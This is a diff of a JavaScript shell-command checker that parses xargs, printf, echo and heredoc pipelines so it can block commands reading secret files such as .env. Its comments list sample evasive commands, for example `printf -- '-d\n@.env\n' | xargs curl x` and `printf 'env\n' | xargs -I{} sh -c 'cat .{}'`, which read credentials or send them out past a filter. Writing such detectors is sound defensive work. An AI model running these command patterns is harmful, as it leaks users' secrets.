 
 // shellOptions's two readings of the options: as clusters, and with one-dash long options.
 function shellReadings(operands) {
-  return [shellOptions(operands), shellOptions(operands, true)];
+  return [shellOptions(operands), shellOptions(operands, { oneDashLong: true })];
 }
 
 // Whether a path may open a file descriptor (#5492), failing closed rather than following the kernel's links: past
@@ -7993,9 +9305,10 @@ function isFdPath(text) {
 
 // The words a shell may run as its `-c` script, each scanned on its own: the word after the first DASH_C_RE word,
 // as before (`su -c cmd user`, `su - root -c cmd`), and in mode c under shellOptions, the first word after the
-// options (`bash -c -- cmd`), under either of shellReadings, when that is another word. `scriptless` is set when
-// any reading is in mode c with no script word, and `dashC` when the first one is in mode c, from a word that is not
-// a one-dash long option (`-norc` matches DASH_C_RE, but bash reads it as `--norc`).
+// options (`bash -c -- cmd`, `bash -ce cmd -c`), when that is another word: under each of shellReadings, with the long
+// options ended as bash ends them, and past the DASH_C_RE word wherever it sits (`su root -c -- cmd`, #5779).
+// `scriptless` is set when any reading is in mode c with no script word, and `dashC` when the first one is in mode c,
+// from a word that is not a one-dash long option (`-norc` matches DASH_C_RE, but bash reads it as `--norc`).
 function shellScriptOperands(operands) {
   const scripts = [];
   let scriptless = false;
@@ -8004,7 +9317,9 @@ function shellScriptOperands(operands) {
     if (cIdx + 1 < operands.length) scripts.push(operands[cIdx + 1]);
     else scriptless = true;
   }
-  for (const { modeC, operand } of shellReadings(operands)) {
+  const readings = [...shellReadings(operands), shellOptions(operands, { oneDashLong: true, longsEnd: true })];
+  if (cIdx !== -1) readings.push(shellOptions(operands, { longsEnd: true, from: cIdx }));
+  for (const { modeC, operand } of readings) {
     if (modeC && operand === -1) scriptless = true;
     else if (modeC && !scripts.includes(operands[operand])) scripts.push(operands[operand]);
   }
@@ -8511,6 +9826,79 @@ function passesStdinOn(words) {
     || (cmd.base === 'cat' && cmd.operands.every((w) => w.text.startsWith('-'))));
 }
 
+// xargs's options as GNU findutils 4.9 reads them, for finding the command it
+// runs: these short options take a value attached or as the next word (BSD's
+// -J, -R and -S too), `-e`, `-i` and `-l` take one only attached, and these
+// long options take one as `=value` or as the next word (any unambiguous
+// prefix). A short-option word is read flag by flag: the first flag that takes
+// a value takes the rest of the word, or the next word when it ends the word
+// (`-tn 1`, `-0I {}`).
+const XARGS_ONE_RE = /^\s*\+?0*1$/; // a count of 1, as xargs's strtol reads it (`-n01`)
+const XARGS_LONG_VALUE = ['--arg-file', '--delimiter', '--max-args', '--max-chars', '--max-procs', '--process-slot-var'];
+
+// Index of the command xargs runs among operands[from..to), or -1, read by the same option reader as the
+// main xargs scan.
+function xargsCommandIndex(operands, from, to) {
+  const { subIdx } = xargsSubCommand(operands.slice(from, to));
+  return subIdx === -1 ? -1 : subIdx + from;
+}
+
+// The string xargs replaces with each input among its options in
+// operands[from..to): `-I R`, `-IR`, BSD `-J R`, `-i` / `-iR` and
+// `--replace[=R]` (any unambiguous prefix; `{}` when no R), unless a later
+// `-L`, `-l`, `--max-lines`, or `-n` / `--max-args` with a count other than
+// 1, cancels it. null when xargs appends the input
+// after the command's words. With `cancels` false, nothing cancels it
+// (xargsReplaceStrs).
+function xargsReplaceString(operands, from, to, cancels = true) {
+  let rep = null;
+  for (let m = from; m < to; m++) {
+    const t = operands[m].text;
+    if (t === '--' || t.length < 2 || t[0] !== '-') break;
+    if (t.startsWith('--')) {
+      const eq = t.indexOf('=');
+      const name = eq === -1 ? t : t.slice(0, eq);
+      if (name.length >= 3 && '--replace'.startsWith(name)) {
+        rep = eq === -1 ? '{}' : t.slice(eq + 1);
+      } else if (name.length >= 7 && '--max-lines'.startsWith(name)) {
+        if (cancels) rep = null;
+      } else if (name.length >= 7 && '--max-args'.startsWith(name)) {
+        const v = eq !== -1 ? t.slice(eq + 1) : m + 1 < to ? operands[m + 1].text : '';
+        if (!XARGS_ONE_RE.test(v) && cancels) rep = null;
+        if (eq === -1) m++;
+      } else if (eq === -1 && XARGS_LONG_VALUE.some((l) => l.startsWith(t))) {
+        m++;
+      }
+      continue;
+    }
+    for (let c = 1; c < t.length; c++) {
+      if (t[c] === 'i') {
+        rep = t.slice(c + 1) || '{}';
+        break;
+      }
+      if (t[c] === 'I' || t[c] === 'J') {
+        if (c < t.length - 1) rep = t.slice(c + 1);
+        else if (m + 1 < to) rep = operands[++m].text;
+        break;
+      }
+      // GNU lets the last of -I/-i/--replace and -L/-l/--max-lines/-n win: a
+      // later -L, or -n with any count but 1, puts xargs back to appending
+      // its input.
+      if ((t[c] === 'L' || t[c] === 'l') && cancels) rep = null;
+      if (t[c] === 'n') {
+        const v = c < t.length - 1 ? t.slice(c + 1) : m + 1 < to ? operands[m + 1].text : '';
+        if (!XARGS_ONE_RE.test(v) && cancels) rep = null;
+      }
+      if (XARGS_SHORT_OPTIONAL.includes(t[c])) break;
+      if (XARGS_SHORT_VALUE.includes(t[c])) {
+        if (c === t.length - 1) m++;
+        break;
+      }
+    }
+  }
+  return rep === '' ? null : rep;
+}
+
 // `find … | xargs cat`: the upstream segment's operands become file names the
 // sub-command reads. Only inferred across a real pipe and when stdin is not
 // redirected by `-a`/`--arg-file`. A sub-command that is itself a shell
@@ -8841,10 +10229,11 @@ function readXargsSource(upstreamWords, mention, subIsShell, subOperands, replac
   // xargs splits what it reads at blanks and newlines (#5492), so `echo 'x if=.env' | xargs dd` hands dd `if=.env`:
   // the stage's words, what it writes (a decoded `printf '\x2eenv'` included) and the heredocs and here-strings it
   // is given are each judged whole and piece by piece as an operand, as they are and unquoted, since any stage may
-  // print its words (grep its pattern in the lines it matches, find or ls the names matching theirs). The split is
+  // print its words (grep its pattern in the lines it matches, find or ls the names matching theirs), but not what a
+  // `cat` of named files alone is given, which it never reads (`cat notes.txt <<EOF`, #5779). The split is
   // the same whatever xargs's options: under `-I` or `-0` xargs may keep a piece joined to the rest, which this
   // over-reads.
-  const feeds = stage ? stage.feeds : NO_FEEDS;
+  const feeds = stage && !catsNamedFiles(stage.cmdWords) ? stage.feeds : NO_FEEDS;
   const texts = [...feeds.heredocs, ...feeds.hereStrings];
   for (const w of upstreamWords) texts.push(w.text);
   for (const written of reconstructedScripts(upstreamWords, ctx)) texts.push(written);
@@ -8870,6 +10259,14 @@ function readXargsSource(upstreamWords, mention, subIsShell, subOperands, replac
     if (hit) return hit;
   }
   return null;
+}
+
+// Whether every reading of a stage is a `cat` of files it names outright: no `-`, fd path, expansion, glob or brace
+// among its operands, any of which may be its stdin.
+function catsNamedFiles(words) {
+  const cmds = commandReadings(words);
+  return cmds.length > 0 && cmds.every((cmd) => cmd.base === 'cat' && catReadsFilesOnly(cmd.operands)
+    && !cmd.operands.some((w) => w.substituted || w.procsub !== undefined || /[$`*?[{]/.test(w.text)));
 }
 const XARGS_BLANK_RE = /[\s\0]/;
 // operandNamesSecret for a piece of a blank split, whose `${` may have lost its `}` to the split: then the piece is
@@ -9043,6 +10440,563 @@ function pipedStdin(s, ctx) {
   return result;
 }
 
+// #5779: the words a printf, echo, tee or bare cat in front of xargs feeds it, and the curl it runs. Each xargs
+// call site runs this after the main xargs scan and blocks on either's hit.
+function scanXargsPipeWords(operands, s, bySeg, sepAfter, depth, _reading, ctx) {
+  const options = xargsSubCommand(operands);
+  if (options.subIdx === -1) return null; // no sub-command: xargs defaults to echo
+  // The sub-command is resolved through the same wrappers a top-level command is (`xargs sudo sh -c '…'`,
+  // `xargs timeout 5 sh -c '…'`, `xargs env sh -c '…'`, #6114); nothing but wrappers left reads as the bare word.
+  const resolvedSub = resolveCommand(operands.slice(options.subIdx));
+  // Its prefix's variables are in scope for the scripts it runs, as in scanXargsSub (#5492).
+  const saved = ctx.shellVars;
+  ctx.shellVars = shellVarFrame(saved, resolvedSub ? resolvedSub.assigns : NO_WORDS);
+  try {
+    return xargsPipeWordsRead(operands, options, resolvedSub, s, bySeg, sepAfter, depth, ctx);
+  } finally {
+    ctx.shellVars = saved;
+  }
+}
+
+function xargsPipeWordsRead(operands, { subIdx, argFile }, resolvedSub, s, bySeg, sepAfter, depth, ctx) {
+  const curl = xargsCurlTarget(operands); // the curl it runs, past the wrappers resolveCommand unwraps (#5779)
+  const writtenBase = lastSegment(operands[subIdx].text).toLowerCase();
+  const subBase = resolvedSub ? resolvedSub.base : writtenBase;
+  const subOperands = resolvedSub ? resolvedSub.operands : operands.slice(subIdx + 1);
+  const subIsShell = SHELL_INTERPRETERS.has(subBase);
+  // An arg file other than stdin gives xargs its words, so the piped words are not its arguments. One named in
+  // STDIN_PATHS is the pipe, and its words are read as with no arg file.
+  if (argFile !== null && !STDIN_PATHS.has(xargsUnquoted(argFile))) return null;
+  // The exemption stays keyed on the word as written: a wrapper in front (`xargs sudo ls`) does not make a
+  // command that reads nothing exempt where it was not before, so nothing denied earlier is allowed now.
+  if (curl === null && NON_READING_COMMANDS.has(writtenBase)) return null;
+  // The words xargs reads on stdin: every one is a candidate file name — the NON_READING exemption is bypassed for it,
+  // but the `.env.example|…` suffix exemption in isSecretBasename still holds.
+  const judgeStdinWords = (words) => {
+    if (subIsShell) {
+      // The shell's script comes from xargs itself: `… | xargs sh -c` runs each piped word (quote-removed) as the
+      // script, and `xargs -I{} sh -c 'cat {}'` runs the script with the word substituted for `{}`.
+      const hit = scanXargsShellScripts(subOperands, xargsReplaceStrs(operands, subIdx), words, depth, ctx);
+      if (hit) return hit;
+    }
+    // Each word as written and as xargs hands it on, kept per word list (pipedWordsReadSecret).
+    return pipedWordsReadSecret(words, false, false);
+  };
+  const { hereWords, bodyWords } = ownFeedWords(s, bySeg);
+
+  // A here-string feeds xargs its text as stdin (#6433): each word of it is a candidate.
+  if (hereWords.length) {
+    const hit = judgeStdinWords(hereWords);
+    if (hit) return hit;
+  }
+  // A heredoc is stdin the same way: its body's words are the names xargs reads.
+  if (bodyWords.length) {
+    const hit = judgeStdinWords(bodyWords);
+    if (hit) return hit;
+  }
+
+  const fed = xargsFedReadsSecret(operands, subIdx, subIsShell ? subOperands : null, s, bySeg, sepAfter, curl, depth, ctx);
+  if (fed) return fed;
+
+  const { op, prevSeg } = xargsPrecedingOp(s, bySeg, sepAfter);
+  if (op !== '|' && op !== '|&') return null;
+  if (prevSeg < 0) return null;
+
+  const prevCmd = upstreamCommand(prevSeg, bySeg);
+  if (!prevCmd) return null;
+  const printer = xargsPrinter(prevSeg, bySeg, sepAfter);
+  if (subIsShell) {
+    // The shell's script comes from xargs itself: `… | xargs sh -c` runs each piped word (quote-removed) as the
+    // script, and `xargs -I{} sh -c 'cat {}'` runs the script with the word substituted for `{}`.
+    const hit = pipedShellScriptsRead(operands, subIdx, subOperands, prevCmd, printer, depth, ctx);
+    if (hit) return hit;
+  }
+  return xargsPipedReadsSecret(operands, prevCmd, curl, printer);
+}
+
+// The block for a word piped into `xargs … SHELL -c` that the shell runs as
+// its script or with the word put into it (scanXargsShellScripts), or null:
+// the upstream command's words as written, then the words a printf or echo
+// prints (printedWords: `printf 'env\n' | xargs -I{} sh -c 'cat .{}'`), also
+// when a `tee` or a bare `cat` passes them on (xargsPrinter).
+function pipedShellScriptsRead(operands, subIdx, subOperands, prev, printer, depth, ctx) {
+  const replaceStrs = xargsReplaceStrs(operands, subIdx);
+  return scanXargsShellScripts(subOperands, replaceStrs, prev.operands, depth, ctx)
+    || (printer !== null && scanXargsShellScripts(subOperands, replaceStrs, printedWords(printer, operands, xargsCommandIndex(operands, 0, operands.length)), depth, ctx))
+    || null;
+}
+
+// The printf or echo whose output an xargs reads from segment `prevSeg`: that
+// segment's command, or the one upstream of each `tee` or bare `cat` that
+// passes its stdin on (passesStdinOn: `printf 'env\n' | tee f | xargs …`),
+// or null. It is found once per segment, and each segment walked is charged to
+// the reader budget.
+const xargsPrinterBySegMap = new WeakMap();
+function xargsPrinter(prevSeg, bySeg, sepAfter) {
+  let found = xargsPrinterBySegMap.get(bySeg);
+  if (!found) xargsPrinterBySegMap.set(bySeg, (found = new Map()));
+  if (!found.has(prevSeg)) found.set(prevSeg, findXargsPrinter(prevSeg, bySeg, sepAfter));
+  return found.get(prevSeg);
+}
+function findXargsPrinter(prevSeg, bySeg, sepAfter) {
+  let seg = prevSeg;
+  for (;;) {
+    const cmd = upstreamCommand(seg, bySeg);
+    if (!cmd) return null;
+    if (cmd.base === 'printf' || cmd.base === 'echo') return cmd;
+    const tokens = bySeg.get(seg) || [];
+    chargeReader(tokens.length);
+    // One given a heredoc or here-string prints that, not the pipe (xargsFedText reads it).
+    const fed = ((heredocBodiesBySegMap.get(bySeg) || new Map()).get(seg) || []).length > 0 || hereStringTargets(tokens).length > 0;
+    if (fed || !passesStdinOn(commandWords(tokens))) return null;
+    const { op, prevSeg: up } = precedingOp(seg, bySeg, sepAfter);
+    if (!((op === '|' || op === '|&') && up >= 0)) return null;
+    seg = up;
+  }
+}
+
+// precedingOp for an xargs segment, found once per segment: `find` runs many
+// xargs in one segment, and precedingOp walks every wordless segment before it.
+const xargsPrecedingOpBySegMap = new WeakMap();
+function xargsPrecedingOp(s, bySeg, sepAfter) {
+  let found = xargsPrecedingOpBySegMap.get(bySeg);
+  if (!found) xargsPrecedingOpBySegMap.set(bySeg, (found = new Map()));
+  if (!found.has(s)) found.set(s, precedingOp(s, bySeg, sepAfter));
+  return found.get(s);
+}
+
+// The command of segment `prevSeg`, resolved once per segment: `find` runs
+// many xargs in one segment, and each reads the same piped words, so the
+// readings of those words (pipedWordsReadSecret, certOptionPiped) are kept by
+// the word list this returns.
+const upstreamCommandBySegMap = new WeakMap();
+function upstreamCommand(prevSeg, bySeg) {
+  let found = upstreamCommandBySegMap.get(bySeg);
+  if (!found) upstreamCommandBySegMap.set(bySeg, (found = new Map()));
+  if (!found.has(prevSeg)) found.set(prevSeg, resolveCommand((bySeg.get(prevSeg) || []).filter((t) => t.kind === 'word')));
+  return found.get(prevSeg);
+}
+
+// The curl that `xargs` runs, as { runs, subCmd } (the index of the command
+// xargs runs, and of the curl behind its wrappers), or null. The xargs-to-curl
+// reading lives in this helper and the next, not in scanXargsPipe, so that
+// function's stack frame stays next's size: it is on the stack under a piped
+// sub-shell's scan (see curlOperandOpensSecret).
+function xargsCurlTarget(operands) {
+  const runs = xargsCommandIndex(operands, 0, operands.length);
+  const subCmd = runs === -1 ? -1 : launchedCommandIndex(operands, runs, operands.length);
+  return subCmd !== -1 && CURL_COMMANDS.has(commandName(operands[subCmd].text)) ? { runs, subCmd } : null;
+}
+
+// The block for a piped word that names a secret the xargs sub-command
+// reads (secretRead), or null. `prev` is the upstream command: its operands
+// are the piped words as written, and the words `printer` prints are judged
+// too (printedWords): `prev` itself where it is `printf` or `echo`, or one
+// upstream of a `tee` or bare `cat` (xargsPrinter).
+function xargsPipedReadsSecret(operands, prev, curl, printer = prev) {
+  const piped = prev.operands;
+  // They become curl's arguments when that command is curl: `xargs sudo curl`.
+  // A piped word is a cert option's value where the sub-command's cert option
+  // has its value slot open to the input: the option is the last word (xargs
+  // appends the input), or its value holds the replace string
+  // (`xargs -I{} curl --cert {}`, `-E{}`).
+  const toCurl = curl !== null;
+  const subCmd = toCurl ? curl.subCmd : -1;
+  const rep = toCurl ? xargsReplaceString(operands, 0, curl.runs) : null;
+  let certPiped = false;
+  for (let k = toCurl ? subCmd + 1 : operands.length; k < operands.length && !certPiped; k++) {
+    const t = operands[k].text;
+    const v = curlAttachedCertValue(t);
+    if (rep !== null && v !== null && v.includes(rep)) certPiped = true;
+    else if (curlTakesCertValue(t)) {
+      const next = operands[k + 1];
+      certPiped = rep === null ? !next : next !== undefined && next.text.includes(rep);
+    }
+  }
+  // And where a piped word is such an option put in by the replace string, the
+  // sub-command word after that string is its value
+  // (`printf -E | xargs -I{} curl {} f:pw`), quoted or not (`echo '"-E"'`).
+  const printed = printer === null ? [] : printedWords(printer, operands, toCurl ? curl.runs : xargsCommandIndex(operands, 0, operands.length));
+  if (toCurl && rep !== null && (certOptionPiped(piped) || certOptionPiped(printed))) {
+    for (let k = subCmd + 1; k + 1 < operands.length; k++) {
+      if (operands[k].text.includes(rep) && curlCertValueOpensSecret(operands[k + 1].text)) return secretRead(curlOpened);
+    }
+  }
+  return pipedWordsReadSecret(piped, toCurl, certPiped) || pipedWordsReadSecret(printed, toCurl, certPiped);
+}
+
+// Whether one of `words` is a cert option, as written or as xargs hands it
+// on, kept per word list.
+const certOptionPipedByWords = new WeakMap();
+function certOptionPiped(words) {
+  if (!certOptionPipedByWords.has(words)) {
+    certOptionPipedByWords.set(words, words.some((w) => curlTakesCertValue(w.text) || curlTakesCertValue(xargsUnquoted(w.text))));
+  }
+  return certOptionPipedByWords.get(words);
+}
+
+// The block for one of `words`, piped into xargs, that names a secret its
+// sub-command reads (curl's when `toCurl`), or null; kept per word list and
+// flags, since each xargs that `find` runs reads the same words.
+const pipedWordsVerdicts = new WeakMap();
+function pipedWordsReadSecret(words, toCurl, certPiped) {
+  let found = pipedWordsVerdicts.get(words);
+  if (!found) pipedWordsVerdicts.set(words, (found = new Map()));
+  const key = (toCurl ? 2 : 0) + (certPiped ? 1 : 0);
+  if (!found.has(key)) found.set(key, findPipedWordSecret(words, toCurl, certPiped));
+  return found.get(key);
+}
+function findPipedWordSecret(words, toCurl, certPiped) {
+  for (let j = 0; j < words.length; j++) {
+    const w = words[j];
+    if (operandNamesSecret(w.text)) return secretRead(w.text);
+    // xargs removes quotes and backslashes from the words it reads on stdin, so `@".env"` reaches the
+    // sub-command as `@.env` (#6114): the word is judged the way the sub-command receives it too.
+    const received = xargsUnquoted(w.text);
+    if (received !== w.text && operandNamesSecret(received)) return secretRead(w.text);
+    if (!toCurl) continue;
+    if (curlWordOpensSecret(w.text) || curlCertOpensSecret(words, j)) return secretRead(curlOpened);
+    // curl reads the quote-removed word's value too (`-d@".env"`, `--cert ".env":pw`).
+    if (received !== w.text && (curlWordOpensSecret(received) || (certPiped && curlCertValueOpensSecret(received)))) return secretRead(curlOpened);
+    if (curlCertOpensSecretUnquoted(words, j)) return secretRead(curlOpened);
+    if (certPiped && curlCertValueOpensSecret(w.text)) return secretRead(curlOpened);
+  }
+  return null;
+}
+
+// curlCertOpensSecret over the words as xargs hands them on, quotes and
+// backslashes removed (`--cert ".env":pw`, `-E .env\:pw`); false where neither
+// word had any to remove, which curlCertOpensSecret has already judged.
+function curlCertOpensSecretUnquoted(words, k) {
+  const t = xargsUnquoted(words[k].text);
+  const prev = k > 0 ? xargsUnquoted(words[k - 1].text) : null;
+  if (t === words[k].text && (prev === null || prev === words[k - 1].text)) return false;
+  let v = curlAttachedCertValue(t);
+  if (v === null && prev !== null && curlTakesCertValue(prev)) v = t;
+  return v !== null && curlCertValueOpensSecret(v);
+}
+
+// The text an xargs in segment `s` reads on stdin from a here-string or a
+// heredoc: its own (`xargs cat <<< .env`, `xargs curl x <<EOF`), or one that a
+// bare `cat` upstream prints, through any `tee` or bare `cat` that passes it
+// on (`cat <<EOF | xargs curl x`), as { text, own }, `own` true for the
+// first; null for any other stdin. A pipe from printf or echo is read as
+// printedWords reads it, and a file (`xargs cat < list`) is not read.
+// It is found once per segment (xargsFedTextBySegMap): `find` runs many xargs
+// in one segment, and each would walk the same tokens again.
+const CAT_SHOW_ENDS_RE = /^-(?:[a-zA-Z]*[AeE]|-show-[ae])/;
+const xargsFedTextBySegMap = new WeakMap();
+function xargsFedText(s, bySeg, sepAfter) {
+  let found = xargsFedTextBySegMap.get(bySeg);
+  if (!found) xargsFedTextBySegMap.set(bySeg, (found = new Map()));
+  if (!found.has(s)) found.set(s, findXargsFedText(s, bySeg, sepAfter));
+  return found.get(s);
+}
+function findXargsFedText(s, bySeg, sepAfter) {
+  const own = segmentFedText(s, bySeg);
+  if (own !== null) return { text: own, own: true };
+  let seg = s;
+  let ends = false; // a cat on the way ends each line it prints with a `$`
+  for (;;) {
+    const { op, prevSeg } = precedingOp(seg, bySeg, sepAfter);
+    if (!((op === '|' || op === '|&') && prevSeg >= 0)) return null;
+    const cmd = resolveCommand(commandWords(bySeg.get(prevSeg) || []));
+    if (!cmd || (cmd.base !== 'cat' && cmd.base !== 'tee')) return null;
+    ends = ends || (cmd.base === 'cat' && cmd.operands.some((w) => CAT_SHOW_ENDS_RE.test(w.text)));
+    const fed = segmentFedText(prevSeg, bySeg);
+    if (fed !== null) {
+      if (cmd.base === 'cat' && catReadsFilesOnly(cmd.operands)) return null;
+      return { text: ends ? fed.replace(/\n|$/g, '$$$&') : fed, own: false };
+    }
+    if (cmd.base === 'cat' && !cmd.operands.every((w) => w.text.startsWith('-'))) return null;
+    seg = prevSeg;
+  }
+}
+
+// The heredoc bodies and here-string words given to segment `s`, joined, or
+// null. Each token walked is charged to the reader budget.
+function segmentFedText(s, bySeg) {
+  chargeReader((bySeg.get(s) || []).length);
+  const heredocs = ((heredocBodiesBySegMap.get(bySeg) || new Map()).get(s) || []).map((h) => h.text);
+  const parts = [...heredocs, ...hereStringTargets(bySeg.get(s) || [])];
+  return parts.length > 0 ? parts.join('\n') : null;
+}
+
+// The block for a word xargs reads from the text xargsFedText finds, read as
+// a piped word is (xargsPipedReadsSecret), and as a shell's script when xargs
+// runs a shell (`shellOperands`, else null); null when there is no such text.
+// Each character is charged to the reader budget for the words cut from it,
+// as printed text is (PRINTED_WORD_COST).
+function xargsFedReadsSecret(operands, subIdx, shellOperands, s, bySeg, sepAfter, curl, depth, ctx) {
+  const words = xargsFedWords(operands, s, bySeg, sepAfter, curl !== null ? curl.runs : xargsCommandIndex(operands, 0, operands.length));
+  if (words === null) return null;
+  const hit = shellOperands === null ? null : scanXargsShellScripts(shellOperands, xargsReplaceStrs(operands, subIdx), words, depth, ctx);
+  return hit || xargsPipedReadsSecret(operands, { base: '', operands: words }, curl);
+}
+
+// The words of segment `s`'s own here-strings and heredoc bodies, as { hereWords, bodyWords }, found once per
+// segment.
+const ownFeedWordsBySegMap = new WeakMap();
+function ownFeedWords(s, bySeg) {
+  let found = ownFeedWordsBySegMap.get(bySeg);
+  if (!found) ownFeedWordsBySegMap.set(bySeg, (found = new Map()));
+  if (!found.has(s)) {
+    found.set(s, {
+      hereWords: hereStringTargets(bySeg.get(s) || []).flatMap((text) => splitOutsideParams(text)).map((text) => ({ text })),
+      bodyWords: ((heredocBodiesBySegMap.get(bySeg) || new Map()).get(s) || [])
+        .flatMap((h) => splitOutsideParams(h.text)).map((text) => ({ text })),
+    });
+  }
+  return found.get(s);
+}
+
+// What a knowable `printf` or `echo` upstream of xargs prints, cut into the
+// words xargs could read from it, as { text } objects; [] for any other
+// command. The words as written miss what only the printing makes: the
+// escapes in printf's format and in its `%b` arguments, and in echo's operands
+// (`printf -- '-d\n@.env\n' | xargs curl x`, `printf '.env\n' | xargs cat`).
+// The text is cut at blanks, newlines and NULs and at a `-d` delimiter, and
+// each line counts as a word too (`-I`, `-L`), which is every way xargs splits
+// it and more, so a reading this adds can deny a command xargs would hand an
+// argument other than the one judged; the words as written are still judged
+// (xargsPipedReadsSecret), so nothing denied before is allowed now. echo's
+// escapes are decoded under `-e` only. The printed text is
+// charged to the reader budget (chargeReader), since printf repeats its format
+// while arguments are left.
+const printedWordsByPrev = new WeakMap();
+function printedWords(prev, operands, runs) {
+  if (prev.base !== 'printf' && prev.base !== 'echo') return [];
+  let found = printedWordsByPrev.get(prev);
+  if (!found) {
+    found = { text: prev.base === 'printf' ? printfWords(prev.operands) : echoOutput(prev.operands), cuts: new Map() };
+    printedWordsByPrev.set(prev, found);
+  }
+  if (found.text === null) return [];
+  const to = runs === -1 ? operands.length : runs;
+  const key = JSON.stringify([xargsDelimiterOption(operands, to), xargsReplaceString(operands, 0, to) !== null]);
+  if (!found.cuts.has(key)) {
+    // Each cut after the first is charged as the first was when it was printed.
+    if (found.cuts.size > 0) chargeReader(found.text.length * (1 + PRINTED_WORD_COST));
+    found.cuts.set(key, xargsReadWords(found.text, operands, runs));
+  }
+  return found.cuts.get(key);
+}
+
+// The words xargs could read from `text` on its stdin, cut as printedWords
+// describes, as { text } objects. `runs` is the index of the command xargs
+// runs in `operands`, or -1.
+function xargsReadWords(text, operands, runs) {
+  const to = runs === -1 ? operands.length : runs;
+  const delimiter = xargsDelimiterOption(operands, to);
+  const lines = xargsReplaceString(operands, 0, to) !== null;
+  // The text was charged as it was printed (printfOutput, echoOutput); under
+  // -I its lines are judged as words too, and are charged again for that.
+  if (lines) chargeReader(text.length * PRINTED_WORD_COST);
+  // Blanks, and the delimiter -d names, end a word; a newline or a NUL ends a line too.
+  const sep = delimiter === null ? /[ \t]/ : new RegExp(`[ \t${delimiter.replace(/[\\\]^-]/g, '\\$&')}]`);
+  const words = [];
+  const cut = (part) => { if (part !== '') words.push({ text: part }); };
+  for (const line of text.split(/[\n\0]/)) {
+    const pieces = line.split(sep);
+    // A line is a word of its own only under -I, and only where it holds more than one piece.
+    if (lines && pieces.length > 1) cut(line.replace(/^[ \t]+/, ''));
+    for (const piece of pieces) cut(piece);
+  }
+  return words;
+}
+
+// The reader-budget charge per character of printed text, on top of one for
+// printing it, for judging the words cut from it (printedWords): each is read
+// as an operand and, under curl, as a -F value under three grammars and as an
+// @file value. At this rate a line whose printed text could hold the most
+// words is denied as too complex in well under a second, before the text is
+// held whole.
+const PRINTED_WORD_COST = 16;
+
+// What the printf `operands` prints for xargs to read, or null when it is given no format or its first word is an option.
+// Each use of the format is charged to the reader budget, and the text it printed at PRINTED_WORD_COST.
+function printfWords(operands) {
+  const texts = operands.map((w) => w.text);
+  // bash and zsh read a first word starting with `-` as an option, and print
+  // nothing for it: `-v var` prints into a variable, any other is refused.
+  if (texts.length && texts[0] !== '--' && texts[0].length > 1 && texts[0][0] === '-') return null;
+  if (texts[0] === '--') texts.shift();
+  return texts.length ? printfOutput(texts, chargeReader, (n) => chargeReader(n * (1 + PRINTED_WORD_COST))) : null;
+}
+
+// What printf prints for `texts`, its format and arguments (bash's builtin: escapes in the format,
+// `%s`/`%q`/`%b`/`%c` conversions with a precision, the format repeated while
+// arguments are left, `%(fmt)T`'s text). A numeric
+// conversion prints a number, which names no file, so it is read as `0`; a
+// conversion bash refuses ends the output, as bash's error does. The one reader of a printf's output but the stdin
+// model's (printedText): a shell's and xargs's stages read it through scriptsWritten (#5492), xargs's words through
+// printfWords (#5779), each charging its own budget: `onPass` is called with the format's length before each use of it,
+// `onPrinted` with the characters it printed after.
+function printfOutput([format, ...args], onPass, onPrinted = () => {}) {
+  let out = '';
+  let a = 0;
+  const charged = (start) => onPrinted(out.length - start);
+  for (;;) {
+    onPass(format.length);
+    const from = a;
+    const start = out.length;
+    let k = 0;
+    while (k < format.length) {
+      const ch = format[k];
+      if (ch === '\\') {
+        const e = printfEscape(format, k, 'format');
+        out += e.text;
+        k = e.next;
+        continue;
+      }
+      if (ch !== '%') { out += ch; k++; continue; }
+      let j = k + 1;
+      if (format[j] === '%') { out += '%'; k = j + 1; continue; }
+      while (j < format.length && "-+ #0'".includes(format[j])) j++;
+      if (format[j] === '*') { a++; j++; } else while (j < format.length && format[j] >= '0' && format[j] <= '9') j++;
+      let precision = -1;
+      if (format[j] === '.') {
+        j++;
+        // A negative `*` precision is taken as none, as bash takes it.
+        if (format[j] === '*') { precision = parseInt(args[a] || '0', 10) || 0; if (precision < 0) precision = -1; a++; j++; } else {
+          const p = j;
+          while (j < format.length && format[j] >= '0' && format[j] <= '9') j++;
+          precision = parseInt(format.slice(p, j) || '0', 10);
+        }
+      }
+      while (j < format.length && 'hlLjzt'.includes(format[j])) j++;
+      // `%(fmt)T` prints the time as strftime writes `fmt`: its text as it is,
+      // each conversion a number or a name of the date, read as `0`.
+      if (format[j] === '(') {
+        const close = format.indexOf(')T', j);
+        if (close === -1) { charged(start); return out; }
+        out += format.slice(j + 1, close).replace(/%(.?)/g, (m, c) => (c === '%' ? '%' : '0'));
+        a++;
+        k = close + 2;
+        continue;
+      }
+      const conv = format[j];
+      const arg = a < args.length ? args[a] : '';
+      const cutTo = (t) => (precision >= 0 ? t.slice(0, precision) : t);
+      if (conv === 's' || conv === 'q' || conv === 'Q') { out += cutTo(arg); a++; } else if (conv === 'b') {
+        const e = printfEscapes(arg, 'b');
+        out += cutTo(e.text);
+        a++;
+        if (e.stop) { charged(start); return out; }
+      } else if (conv === 'c') { out += arg.slice(0, 1); a++; } else if (conv !== undefined && 'diouxXeEfFgGaA'.includes(conv)) {
+        out += '0';
+        a++;
+      } else {
+        charged(start);
+        return out;
+      }
+      k = j + 1;
+    }
+    charged(start);
+    if (a >= args.length || a === from) break;
+  }
+  return out;
+}
+
+// What echo prints for `operands`: its leading `-n`/`-e`/`-E` words are
+// options, and its escapes are decoded when the last of `-e`/`-E` is `-e`.
+function echoOutput(operands) {
+  let start = 0;
+  let decode = false;
+  while (start < operands.length && /^-[neE]+$/.test(operands[start].text)) {
+    const t = operands[start].text;
+    const e = t.lastIndexOf('e');
+    const E = t.lastIndexOf('E');
+    if (e !== -1 || E !== -1) decode = e > E;
+    start++;
+  }
+  const text = operands.slice(start).map((w) => w.text).join(' ');
+  chargeReader(text.length * (1 + PRINTED_WORD_COST));
+  return decode ? printfEscapes(text, 'echo').text : text;
+}
+
+// `text` with its backslash escapes decoded, as { text, stop }, the way bash
+// decodes them for `mode`: 'format', printf's format (`\nnn` octal, `\c`
+// kept); 'echo', echo -e's operands (`\0nnn` octal); 'b', a printf `%b`
+// argument, and the operands of a dash or zsh echo (`\0nnn` and `\nnn` octal).
+// Under 'echo' and 'b' a `\c` ends all output (stop) and `\"`, `\'` and `\?`
+// keep their backslash.
+function printfEscapes(text, mode) {
+  let out = '';
+  let k = 0;
+  while (k < text.length) {
+    if (text[k] !== '\\') { out += text[k++]; continue; }
+    if (mode !== 'format' && text[k + 1] === 'c') return { text: out, stop: true };
+    const e = printfEscape(text, k, mode);
+    out += e.text;
+    k = e.next;
+  }
